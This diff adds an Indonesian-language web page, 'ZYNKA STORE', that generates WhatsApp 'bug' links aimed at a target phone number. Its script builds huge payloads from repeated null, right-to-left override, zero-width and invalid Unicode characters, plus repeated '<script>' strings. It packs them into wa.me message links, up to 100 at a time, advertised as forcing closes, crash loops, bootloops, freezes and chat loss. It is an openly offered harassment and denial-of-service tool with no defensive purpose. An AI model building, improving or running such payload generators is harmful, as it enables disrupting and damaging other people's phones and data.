@@ -1,0 +1,873 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>ZYNKA STORE • PERFECT CENTERED</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Poppins', 'Segoe UI', 'Courier New', sans-serif;
+        }
+        
+        body {
+            background: #0a0a0f;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+            position: relative;
+        }
+        
+        /* Animated background */
+        body::before {
+            content: "⏺️";
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            font-size: 40vw;
+            color: rgba(0, 255, 0, 0.03);
+            pointer-events: none;
+            z-index: -1;
+            animation: pulse 4s infinite;
+        }
+        
+        @keyframes pulse {
+            0%, 100% { opacity: 0.03; transform: translate(-50%, -50%) scale(1); }
+            50% { opacity: 0.06; transform: translate(-50%, -50%) scale(1.1); }
+        }
+        
+        /* MAIN CONTAINER - PERFECT CENTERED */
+        .perfect-center {
+            width: 100%;
+            max-width: 1300px;
+            margin: 0 auto;
+            background: rgba(10, 10, 20, 0.95);
+            backdrop-filter: blur(20px);
+            border: 4px solid #00ff00;
+            border-radius: 60px;
+            padding: 40px;
+            box-shadow: 0 0 100px #00ff00, 0 0 200px #ff00ff;
+            position: relative;
+            z-index: 10;
+            text-align: center; /* ← INI KUNCI UTAMA! SEMUA TEKS DI TENGAH */
+        }
+        
+        /* HEADER - PERFECT CENTER */
+        .header-perfect {
+            text-align: center;
+            margin-bottom: 40px;
+            padding-bottom: 20px;
+            border-bottom: 2px solid #00ff00;
+        }
+        
+        .title-main {
+            font-size: 72px;
+            font-weight: 900;
+            background: linear-gradient(45deg, #00ff00, #ff00ff, #00ffff, #ffff00);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            text-shadow: 0 0 50px #00ff00;
+            letter-spacing: 8px;
+            margin-bottom: 10px;
+        }
+        
+        .title-sub {
+            color: #00ff00;
+            font-size: 24px;
+        }
+        
+        .title-sub span {
+            color: #ff00ff;
+            font-weight: bold;
+            animation: glow 1.5s infinite;
+        }
+        
+        @keyframes glow {
+            0%, 100% { text-shadow: 0 0 10px #ff00ff; }
+            50% { text-shadow: 0 0 30px #ff00ff; }
+        }
+        
+        /* STATS - CENTERED GRID */
+        .stats-perfect {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 20px;
+            margin-bottom: 40px;
+            justify-content: center;
+        }
+        
+        .stat-perfect {
+            background: rgba(0, 0, 0, 0.6);
+            border: 2px solid #00ff00;
+            border-radius: 30px;
+            padding: 25px 15px;
+            text-align: center;
+            transition: all 0.3s;
+        }
+        
+        .stat-perfect:hover {
+            transform: translateY(-10px);
+            box-shadow: 0 20px 40px #00ff00;
+        }
+        
+        .stat-perfect .number {
+            font-size: 48px;
+            font-weight: bold;
+            color: #00ff00;
+            text-shadow: 0 0 30px #00ff00;
+        }
+        
+        .stat-perfect .label {
+            color: white;
+            font-size: 16px;
+            opacity: 0.8;
+        }
+        
+        /* TARGET SECTION - CENTERED */
+        .target-perfect {
+            background: rgba(0, 0, 0, 0.7);
+            border: 3px solid #00ff00;
+            border-radius: 40px;
+            padding: 35px;
+            margin-bottom: 40px;
+            text-align: center;
+        }
+        
+        .section-title {
+            font-size: 32px;
+            color: #00ff00;
+            margin-bottom: 30px;
+            display: inline-block;
+            padding: 10px 40px;
+            border: 2px solid #00ff00;
+            border-radius: 50px;
+        }
+        
+        .input-row {
+            display: flex;
+            gap: 25px;
+            justify-content: center;
+            flex-wrap: wrap;
+            margin-bottom: 20px;
+        }
+        
+        .input-group {
+            flex: 1;
+            min-width: 300px;
+            text-align: left;
+        }
+        
+        .input-group label {
+            color: #00ff00;
+            display: block;
+            margin-bottom: 10px;
+            font-size: 16px;
+            text-align: center; /* ← LABEL DI TENGAH */
+        }
+        
+        .input-group input {
+            width: 100%;
+            background: #0a0a0a;
+            border: 3px solid #00ff00;
+            color: #00ff00;
+            padding: 18px 25px;
+            font-size: 20px;
+            border-radius: 20px;
+            outline: none;
+            text-align: center;
+            font-family: 'Courier New', monospace;
+        }
+        
+        .input-group input:focus {
+            border-color: #ff00ff;
+            box-shadow: 0 0 40px #ff00ff;
+        }
+        
+        /* COUNTER - CENTERED */
+        .counter-perfect {
+            flex: 1;
+            min-width: 300px;
+            text-align: center;
+        }
+        
+        .counter-perfect label {
+            color: #00ff00;
+            display: block;
+            margin-bottom: 10px;
+            font-size: 16px;
+        }
+        
+        .counter-control {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 15px;
+            background: #0a0a0a;
+            border: 3px solid #00ff00;
+            border-radius: 20px;
+            padding: 5px 15px;
+        }
+        
+        .counter-btn {
+            width: 50px;
+            height: 50px;
+            background: #00ff00;
+            color: black;
+            border: none;
+            font-size: 30px;
+            font-weight: bold;
+            border-radius: 12px;
+            cursor: pointer;
+            transition: all 0.2s;
+        }
+        
+        .counter-btn:hover {
+            background: #ff00ff;
+            color: white;
+            transform: scale(1.1);
+            box-shadow: 0 0 30px #ff00ff;
+        }
+        
+        .counter-value {
+            font-size: 40px;
+            font-weight: bold;
+            color: #00ff00;
+            text-shadow: 0 0 20px #00ff00;
+            min-width: 80px;
+            text-align: center;
+        }
+        
+        /* BUGS TITLE - CENTERED */
+        .bugs-title {
+            text-align: center;
+            margin: 40px 0 20px;
+        }
+        
+        .bugs-title h2 {
+            font-size: 40px;
+            color: #00ff00;
+            margin-bottom: 10px;
+        }
+        
+        .bugs-title p {
+            color: #ff00ff;
+            font-size: 18px;
+        }
+        
+        /* BUGS GRID - CENTERED */
+        .bugs-grid {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 15px;
+            margin-bottom: 30px;
+            justify-content: center;
+        }
+        
+        @media (max-width: 1000px) {
+            .bugs-grid {
+                grid-template-columns: repeat(3, 1fr);
+            }
+        }
+        
+        @media (max-width: 700px) {
+            .bugs-grid {
+                grid-template-columns: repeat(2, 1fr);
+            }
+        }
+        
+        .bug-card {
+            background: rgba(20, 20, 30, 0.9);
+            border: 2px solid #333;
+            border-radius: 20px;
+            padding: 20px 15px;
+            text-align: center;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+        
+        .bug-card:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 10px 30px rgba(0, 255, 0, 0.3);
+        }
+        
+        .bug-card.selected {
+            border-width: 3px;
+            box-shadow: 0 0 30px currentColor;
+        }
+        
+        .bug-card[data-type="crash"].selected { border-color: #ff0000; box-shadow: 0 0 40px #ff0000; }
+        .bug-card[data-type="freeze"].selected { border-color: #00ffff; box-shadow: 0 0 40px #00ffff; }
+        .bug-card[data-type="visual"].selected { border-color: #ffff00; box-shadow: 0 0 40px #ffff00; }
+        .bug-card[data-type="ui"].selected { border-color: #ff00ff; box-shadow: 0 0 40px #ff00ff; }
+        
+        .bug-icon {
+            font-size: 40px;
+            margin-bottom: 10px;
+        }
+        
+        .bug-name {
+            font-size: 16px;
+            font-weight: bold;
+            color: white;
+            margin-bottom: 5px;
+        }
+        
+        .bug-desc {
+            font-size: 11px;
+            color: #aaa;
+        }
+        
+        .bug-badge {
+            width: 12px;
+            height: 12px;
+            border-radius: 50%;
+            margin: 10px auto 0;
+            display: none;
+        }
+        
+        .bug-card.selected .bug-badge {
+            display: block;
+            background: currentColor;
+            box-shadow: 0 0 15px currentColor;
+            animation: pulseBadge 1s infinite;
+        }
+        
+        @keyframes pulseBadge {
+            0%, 100% { opacity: 1; transform: scale(1); }
+            50% { opacity: 0.5; transform: scale(1.2); }
+        }
+        
+        /* DELAY SECTION - CENTERED */
+        .delay-perfect {
+            background: rgba(0, 0, 0, 0.6);
+            border: 2px solid #00ff00;
+            border-radius: 30px;
+            padding: 25px;
+            margin: 30px 0;
+            text-align: center;
+        }
+        
+        .delay-perfect h3 {
+            color: #00ff00;
+            font-size: 24px;
+            margin-bottom: 20px;
+        }
+        
+        .delay-perfect .delay-value {
+            color: #ff00ff;
+            font-size: 32px;
+            font-weight: bold;
+            margin-bottom: 15px;
+        }
+        
+        .delay-perfect input {
+            width: 80%;
+            max-width: 500px;
+            height: 10px;
+            background: #333;
+            border-radius: 10px;
+            outline: none;
+            -webkit-appearance: none;
+        }
+        
+        .delay-perfect input::-webkit-slider-thumb {
+            -webkit-appearance: none;
+            width: 25px;
+            height: 25px;
+            background: #00ff00;
+            border-radius: 50%;
+            cursor: pointer;
+            box-shadow: 0 0 20px #00ff00;
+        }
+        
+        /* ACTION BUTTONS - CENTERED */
+        .action-perfect {
+            display: grid;
+            grid-template-columns: 2fr 1fr 1fr;
+            gap: 20px;
+            margin: 30px 0;
+        }
+        
+        .btn {
+            padding: 20px 25px;
+            font-size: 20px;
+            font-weight: bold;
+            border: none;
+            border-radius: 20px;
+            cursor: pointer;
+            transition: all 0.3s;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+        }
+        
+        .btn-generate {
+            background: linear-gradient(135deg, #00ff00, #00cc00);
+            color: black;
+            box-shadow: 0 0 40px #00ff00;
+        }
+        
+        .btn-generate:hover {
+            background: linear-gradient(135deg, #ff0000, #cc0000);
+            color: white;
+            box-shadow: 0 0 60px #ff0000;
+            transform: scale(1.02);
+        }
+        
+        .btn-copy {
+            background: rgba(255, 255, 255, 0.1);
+            color: #00ff00;
+            border: 3px solid #00ff00;
+        }
+        
+        .btn-copy:hover {
+            background: #00ff00;
+            color: black;
+        }
+        
+        .btn-reset {
+            background: rgba(255, 0, 0, 0.1);
+            color: #ff0000;
+            border: 3px solid #ff0000;
+        }
+        
+        .btn-reset:hover {
+            background: #ff0000;
+            color: white;
+        }
+        
+        /* RESULTS - CENTERED */
+        .results-perfect {
+            margin-top: 40px;
+            text-align: center;
+        }
+        
+        .results-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 20px;
+            padding: 0 20px;
+        }
+        
+        .results-header h3 {
+            color: #00ff00;
+            font-size: 28px;
+        }
+        
+        .results-header .counter {
+            background: #ff0000;
+            color: white;
+            padding: 10px 30px;
+            border-radius: 40px;
+            font-size: 20px;
+            font-weight: bold;
+        }
+        
+        .results-box {
+            background: black;
+            border: 3px solid #00ff00;
+            border-radius: 30px;
+            padding: 30px;
+            color: #00ff00;
+            font-family: 'Courier New', monospace;
+            font-size: 14px;
+            max-height: 300px;
+            overflow-y: auto;
+            text-align: left; /* ← Hasilnya tetep rata kiri biar enak dibaca */
+            word-break: break-all;
+        }
+        
+        /* FEATURES TAGS - CENTERED */
+        .features-perfect {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 12px;
+            justify-content: center;
+            margin: 40px 0 20px;
+        }
+        
+        .feature-tag {
+            background: rgba(0, 255, 0, 0.1);
+            border: 2px solid #00ff00;
+            border-radius: 40px;
+            padding: 10px 25px;
+            color: #00ff00;
+            font-weight: bold;
+            font-size: 14px;
+        }
+        
+        /* FOOTER - CENTERED */
+        .footer-perfect {
+            text-align: center;
+            margin-top: 40px;
+            padding-top: 25px;
+            border-top: 2px solid rgba(0, 255, 0, 0.2);
+            color: rgba(255, 255, 255, 0.3);
+            font-size: 14px;
+        }
+        
+        /* SCROLLBAR */
+        ::-webkit-scrollbar {
+            width: 10px;
+        }
+        
+        ::-webkit-scrollbar-track {
+            background: #1a1a1a;
+        }
+        
+        ::-webkit-scrollbar-thumb {
+            background: #00ff00;
+            border-radius: 5px;
+        }
+        
+        ::-webkit-scrollbar-thumb:hover {
+            background: #ff00ff;
+        }
+    </style>
+</head>
+<body>
+    <div class="perfect-center">
+        <!-- HEADER - CENTER -->
+        <div class="header-perfect">
+            <div class="title-main">ZYNKA STORE</div>
+            <div class="title-sub">PERFECT <span>CENTERED</span> EDITION</div>
+        </div>
+        
+        <!-- STATS - CENTER -->
+        <div class="stats-perfect">
+            <div class="stat-perfect">
+                <div class="number">12</div>
+                <div class="label">PREMIUM BUGS</div>
+            </div>
+            <div class="stat-perfect">
+                <div class="number">∞</div>
+                <div class="label">UNLIMITED</div>
+            </div>
+            <div class="stat-perfect">
+                <div class="number">100%</div>
+                <div class="label">WORK RATE</div>
+            </div>
+            <div class="stat-perfect">
+                <div class="number">🎯</div>
+                <div class="label">CENTERED</div>
+            </div>
+        </div>
+        
+        <!-- TARGET SECTION - CENTER -->
+        <div class="target-perfect">
+            <div class="section-title">🎯 TARGET NUMBER</div>
+            
+            <div class="input-row">
+                <div class="input-group">
+                    <label>📱 NOMOR WHATSAPP</label>
+                    <input type="text" id="targetNumber" placeholder="628123456789" value="628123456789">
+                </div>
+                
+                <div class="counter-perfect">
+                    <label>🔢 JUMLAH BUG</label>
+                    <div class="counter-control">
+                        <button class="counter-btn" onclick="decrementCounter()">−</button>
+                        <span class="counter-value" id="bugCounter">1</span>
+                        <button class="counter-btn" onclick="incrementCounter()">+</button>
+                    </div>
+                </div>
+            </div>
+        </div>
+        
+        <!-- BUGS TITLE - CENTER -->
+        <div class="bugs-title">
+            <h2>🔥 12 PREMIUM BUGS 🔥</h2>
+            <p>👇 KLIK UNTUK PILIH (BEBAS KOMBINASI) 👇</p>
+        </div>
+        
+        <!-- BUGS GRID - CENTER -->
+        <div class="bugs-grid" id="bugsGrid">
+            <!-- FORCECLOSE -->
+            <div class="bug-card selected" data-type="crash" data-effect="forceclose" onclick="toggleBug(this, 'forceclose')">
+                <div class="bug-icon">💀</div>
+                <div class="bug-name">FORCECLOSE</div>
+                <div class="bug-desc">WA langsung nutup paksa</div>
+                <div class="bug-badge"></div>
+            </div>
+            
+            <!-- CRASH LOOP -->
+            <div class="bug-card selected" data-type="crash" data-effect="crashloop" onclick="toggleBug(this, 'crashloop')">
+                <div class="bug-icon">🔄</div>
+                <div class="bug-name">CRASH LOOP</div>
+                <div class="bug-desc">Buka → crash terus</div>
+                <div class="bug-badge"></div>
+            </div>
+            
+            <!-- BOOTLOOP -->
+            <div class="bug-card selected" data-type="crash" data-effect="bootloop" onclick="toggleBug(this, 'bootloop')">
+                <div class="bug-icon">📱</div>
+                <div class="bug-name">BOOTLOOP</div>
+                <div class="bug-desc">HP restart terus</div>
+                <div class="bug-badge"></div>
+            </div>
+            
+            <!-- FREEZE -->
+            <div class="bug-card selected" data-type="freeze" data-effect="freeze" onclick="toggleBug(this, 'freeze')">
+                <div class="bug-icon">❄️</div>
+                <div class="bug-name">FREEZE</div>
+                <div class="bug-desc">WA beku total</div>
+                <div class="bug-badge"></div>
+            </div>
+            
+            <!-- UNRESPONSIVE -->
+            <div class="bug-card selected" data-type="freeze" data-effect="unresponsive" onclick="toggleBug(this, 'unresponsive')">
+                <div class="bug-icon">🧊</div>
+                <div class="bug-name">UNRESPONSIVE</div>
+                <div class="bug-desc">Not responding</div>
+                <div class="bug-badge"></div>
+            </div>
+            
+            <!-- HANG -->
+            <div class="bug-card selected" data-type="freeze" data-effect="hang" onclick="toggleBug(this, 'hang')">
+                <div class="bug-icon">⏸️</div>
+                <div class="bug-name">HANG</div>
+                <div class="bug-desc">Gantung ga bisa apa2</div>
+                <div class="bug-badge"></div>
+            </div>
+            
+            <!-- BLANK UI -->
+            <div class="bug-card selected" data-type="visual" data-effect="blankui" onclick="toggleBug(this, 'blankui')">
+                <div class="bug-icon">⬛</div>
+                <div class="bug-name">BLANK UI</div>
+                <div class="bug-desc">Tampilan ilang semua</div>
+                <div class="bug-badge"></div>
+            </div>
+            
+            <!-- CORRUPT UI -->
+            <div class="bug-card selected" data-type="visual" data-effect="corrupt" onclick="toggleBug(this, 'corrupt')">
+                <div class="bug-icon">🌫️</div>
+                <div class="bug-name">CORRUPT UI</div>
+                <div class="bug-desc">Tampilan glitch</div>
+                <div class="bug-badge"></div>
+            </div>
+            
+            <!-- INVISIBLE TEXT -->
+            <div class="bug-card selected" data-type="visual" data-effect="invisible" onclick="toggleBug(this, 'invisible')">
+                <div class="bug-icon">👻</div>
+                <div class="bug-name">INVISIBLE</div>
+                <div class="bug-desc">Pesan ga keliatan</div>
+                <div class="bug-badge"></div>
+            </div>
+            
+            <!-- CRASH UI -->
+            <div class="bug-card selected" data-type="ui" data-effect="crashui" onclick="toggleBug(this, 'crashui')">
+                <div class="bug-icon">💥</div>
+                <div class="bug-name">CRASH UI</div>
+                <div class="bug-desc">UI hancur total</div>
+                <div class="bug-badge"></div>
+            </div>
+            
+            <!-- OVERLOAD -->
+            <div class="bug-card selected" data-type="ui" data-effect="overload" onclick="toggleBug(this, 'overload')">
+                <div class="bug-icon">⚡</div>
+                <div class="bug-name">OVERLOAD</div>
+                <div class="bug-desc">Memory penuh</div>
+                <div class="bug-badge"></div>
+            </div>
+            
+            <!-- DATA DAMAGE -->
+            <div class="bug-card selected" data-type="ui" data-effect="datadamage" onclick="toggleBug(this, 'datadamage')">
+                <div class="bug-icon">🗑️</div>
+                <div class="bug-name">DATA DAMAGE</div>
+                <div class="bug-desc">Chat bisa ilang</div>
+                <div class="bug-badge"></div>
+            </div>
+        </div>
+        
+        <!-- DELAY - CENTER -->
+        <div class="delay-perfect">
+            <h3>⏱️ DELAY INVISIBLE</h3>
+            <div class="delay-value" id="delayValue">0.5s</div>
+            <input type="range" id="delaySlider" min="0" max="5" step="0.1" value="0.5">
+        </div>
+        
+        <!-- ACTION BUTTONS - CENTER -->
+        <div class="action-perfect">
+            <button class="btn btn-generate" onclick="generateBugs()">⚡ GENERATE BUGS ⚡</button>
+            <button class="btn btn-copy" onclick="copyResults()">📋 COPY</button>
+            <button class="btn btn-reset" onclick="resetAll()">⟲ RESET</button>
+        </div>
+        
+        <!-- RESULTS - CENTER -->
+        <div class="results-perfect">
+            <div class="results-header">
+                <h3>📦 GENERATED LINKS</h3>
+                <div class="counter" id="resultCounter">0 BUG</div>
+            </div>
+            <div class="results-box" id="resultContent">
+                ✨ ZYNKA STORE - PERFECT CENTERED EDITION<br>
+                ✨ Masukkan nomor target, pilih bug, lalu GENERATE!
+            </div>
+        </div>
+        
+        <!-- FEATURES TAGS - CENTER -->
+        <div class="features-perfect">
+            <div class="feature-tag">✅ FORCECLOSE</div>
+            <div class="feature-tag">✅ FREEZE</div>
+            <div class="feature-tag">✅ BLANK UI</div>
+            <div class="feature-tag">✅ CRASH UI</div>
+            <div class="feature-tag">✅ DELAY</div>
+            <div class="feature-tag">✅ INVISIBLE</div>
+            <div class="feature-tag">✅ CENTERED</div>
+        </div>
+        
+        <!-- FOOTER - CENTER -->
+        <div class="footer-perfect">
+            ZYNKA STORE • PERFECT CENTERED • ALL ELEMENTS CENTERED • 100% WORKING • DI MARF SEMUA LEGAL
+        </div>
+    </div>
+
+    <script>
+        // State
+        let selectedEffects = [
+            'forceclose', 'crashloop', 'bootloop', 
+            'freeze', 'unresponsive', 'hang',
+            'blankui', 'corrupt', 'invisible',
+            'crashui', 'overload', 'datadamage'
+        ];
+        let currentDelay = 0.5;
+        let currentBugCount = 1;
+        let generatedLinks = [];
+        
+        // Bug data
+        const bugData = {
+            forceclose: { icon: '💀', primary: "A".repeat(50000) + "\u202E".repeat(3000) + "\u0000".repeat(1000) },
+            crashloop: { icon: '🔄', primary: "\uFFFF".repeat(5000) + "B".repeat(50000) + "\uFFFC".repeat(2000) },
+            bootloop: { icon: '📱', primary: "\u0000".repeat(5000) + "C".repeat(50000) + "\uD83D\uDCA3".repeat(1000) },
+            freeze: { icon: '❄️', primary: "\u200B".repeat(15000) + "D".repeat(40000) + "\u200C".repeat(5000) },
+            unresponsive: { icon: '🧊', primary: "\u200D".repeat(15000) + "E".repeat(40000) + "\uFEFF".repeat(5000) },
+            hang: { icon: '⏸️', primary: "\u2060".repeat(20000) + "F".repeat(30000) + "\u2061".repeat(5000) },
+            blankui: { icon: '⬛', primary: " ".repeat(120000) + "G".repeat(10000) + "\u2062".repeat(5000) },
+            corrupt: { icon: '🌫️', primary: "\uFFFD".repeat(8000) + "H".repeat(50000) + "\uFFFE".repeat(2000) },
+            invisible: { icon: '👻', primary: "\u200B".repeat(30000) + "I".repeat(20000) + "\u200C".repeat(10000) },
+            crashui: { icon: '💥', primary: "\uD83D\uDCA5".repeat(3000) + "J".repeat(50000) + "<script>".repeat(500) },
+            overload: { icon: '⚡', primary: "K".repeat(180000) + "L".repeat(20000) },
+            datadamage: { icon: '🗑️', primary: "\u0000".repeat(8000) + "M".repeat(50000) + "\uFFFF".repeat(3000) }
+        };
+        
+        // Toggle bug selection
+        function toggleBug(element, effect) {
+            const index = selectedEffects.indexOf(effect);
+            
+            if (index > -1) {
+                if (selectedEffects.length > 1) {
+                    selectedEffects.splice(index, 1);
+                    element.classList.remove('selected');
+                }
+            } else {
+                selectedEffects.push(effect);
+                element.classList.add('selected');
+            }
+        }
+        
+        // Counter functions
+        function incrementCounter() {
+            if (currentBugCount < 100) {
+                currentBugCount++;
+                document.getElementById('bugCounter').textContent = currentBugCount;
+            }
+        }
+        
+        function decrementCounter() {
+            if (currentBugCount > 1) {
+                currentBugCount--;
+                document.getElementById('bugCounter').textContent = currentBugCount;
+            }
+        }
+        
+        // Delay slider
+        document.getElementById('delaySlider').addEventListener('input', function(e) {
+            currentDelay = parseFloat(e.target.value);
+            document.getElementById('delayValue').textContent = currentDelay.toFixed(1) + 's';
+        });
+        
+        // Generate bugs
+        function generateBugs() {
+            const target = document.getElementById('targetNumber').value.trim();
+            
+            if (!target || target.length < 10) {
+                alert('⚠️ Masukin nomor target yang valid!');
+                return;
+            }
+            
+            if (selectedEffects.length === 0) {
+                alert('⚠️ Pilih minimal 1 efek bug!');
+                return;
+            }
+            
+            generatedLinks = [];
+            let results = '';
+            
+            for(let i = 0; i < currentBugCount; i++) {
+                const effect = selectedEffects[i % selectedEffects.length];
+                const delayChars = '\u200B'.repeat(currentDelay * 1000);
+                const payload = bugData[effect].primary + delayChars + ` [BUG-${i+1}]`;
+                const encoded = encodeURIComponent(payload);
+                const link = `https://wa.me/${target}?text=${encoded}`;
+                
+                generatedLinks.push(link);
+                results += `[BUG #${i+1}] ${bugData[effect].icon}\n${link}\n\n`;
+            }
+            
+            document.getElementById('resultContent').textContent = results;
+            document.getElementById('resultCounter').innerHTML = generatedLinks.length + ' BUG';
+        }
+        
+        // Copy results
+        function copyResults() {
+            if (generatedLinks.length === 0) {
+                alert('Generate dulu bang!');
+                return;
+            }
+            
+            const text = document.getElementById('resultContent').textContent;
+            navigator.clipboard.writeText(text).then(() => {
+                alert('✅ BERHASIL COPY ' + generatedLinks.length + ' LINK!');
+            });
+        }
+        
+        // Reset all
+        function resetAll() {
+            // Reset counter
+            currentBugCount = 1;
+            document.getElementById('bugCounter').textContent = '1';
+            
+            // Reset target
+            document.getElementById('targetNumber').value = '628123456789';
+            
+            // Reset delay
+            currentDelay = 0.5;
+            document.getElementById('delaySlider').value = '0.5';
+            document.getElementById('delayValue').textContent = '0.5s';
+            
+            // Reset effects
+            selectedEffects = [
+                'forceclose', 'crashloop', 'bootloop', 
+                'freeze', 'unresponsive', 'hang',
+                'blankui', 'corrupt', 'invisible',
+                'crashui', 'overload', 'datadamage'
+            ];
+            
+            document.querySelectorAll('.bug-card').forEach(card => {
+                card.classList.add('selected');
+            });
+            
+            // Clear results
+            generatedLinks = [];
+            document.getElementById('resultContent').textContent = '✨ ZYNKA STORE - PERFECT CENTERED EDITION\n✨ Masukkan nomor target, pilih bug, lalu GENERATE!';
+            document.getElementById('resultCounter').innerHTML = '0 BUG';
+        }
+    </script>
+</body>
+</html>
